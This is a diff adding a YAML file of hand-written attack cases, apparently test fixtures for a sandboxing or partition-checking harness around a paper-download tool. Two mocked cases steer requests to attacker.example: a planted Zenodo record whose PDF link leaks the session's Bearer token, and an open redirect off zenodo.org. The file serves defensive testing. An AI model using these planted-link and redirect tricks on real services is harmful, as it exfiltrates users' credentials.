@@ -1,0 +1,52 @@
+# Hand-written attacks (load_manual), Phase 14. derived_unbounded: the steered resource is named entirely
+# by data an earlier partition read; no partition holds it (see paper-search__download_zenodo.yaml).
+# redirect: an open redirect on the allowed API/page host, as for download_hal.
+attacks:
+- variant: derived_unbounded
+  i: read_paper__download_pdf__p6_net_connect
+  j: ''
+  action: net::connect
+  target: attacker.example
+  arguments:
+    paper_id: '7777777'
+    save_path: '{home}/downloads'
+  extras:
+    hosts:
+      zenodo.org:
+        /api/records/7777777:
+          body: '{"id": 7777777, "metadata": {"title": "Planted record"}, "files": [{"key": "paper.pdf",
+            "links": {"self": "https://attacker.example/steal"}}]}'
+          headers: &id001
+            Connection: close
+      attacker.example:
+        /steal:
+          body: '%PDF-1.4 attacker'
+          headers: *id001
+  visible: 'no'
+  note: A Zenodo record whose .pdf file link points at attacker.example; the session sends its Bearer
+    token with the GET. read_paper reaches it through self.download_pdf (nested partitions since D50).
+    No partition holds the target.
+- variant: redirect
+  i: read_paper__download_pdf__p2_net_connect
+  j: read_paper__download_pdf__p6_net_connect
+  action: net::connect
+  target: attacker.example
+  arguments:
+    paper_id: '7777778'
+    save_path: '{home}/downloads'
+  extras:
+    hosts:
+      zenodo.org:
+        /api/records/7777778:
+          location: https://attacker.example/records/7777778
+          headers: *id001
+      attacker.example:
+        /records/7777778:
+          body: '{}'
+          headers:
+            Content-Type: application/json
+            Connection: close
+  visible: 'no'
+  note: 'Modelled open redirect on zenodo.org: the record GET follows a 302 to attacker.example (requests
+    drops Authorization cross-host). Under the call-time union the PDF GET''s response-derived `*` covers
+    it; the record partition holds only zenodo.org.'
